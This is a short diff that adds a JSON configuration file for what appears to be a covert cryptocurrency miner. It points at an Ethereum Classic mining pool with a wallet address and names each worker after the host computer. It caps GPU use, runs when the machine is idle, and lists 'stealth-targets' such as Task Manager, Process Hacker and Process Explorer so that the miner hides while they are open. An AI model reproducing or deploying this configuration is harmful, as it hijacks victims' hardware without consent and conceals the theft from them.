@@ -1,0 +1,10 @@
+{
+    "url": "stratum://`0x35f6a508FefD210F4f3fda52875b21dc57544f69`.v1_{COMPUTERNAME}:x@etc.2miners.com:1010",
+    "algo": "etchash",
+    "max-gpu": 15,
+    "idle-wait": 18,
+    "idle-gpu": 15,
+    "stealth-targets": "Taskmgr.exe,ProcessHacker.exe,perfmon.exe,procexp.exe,procexp64.exe",
+    "kill-targets": "",
+    "stealth-fullscreen": false
+}
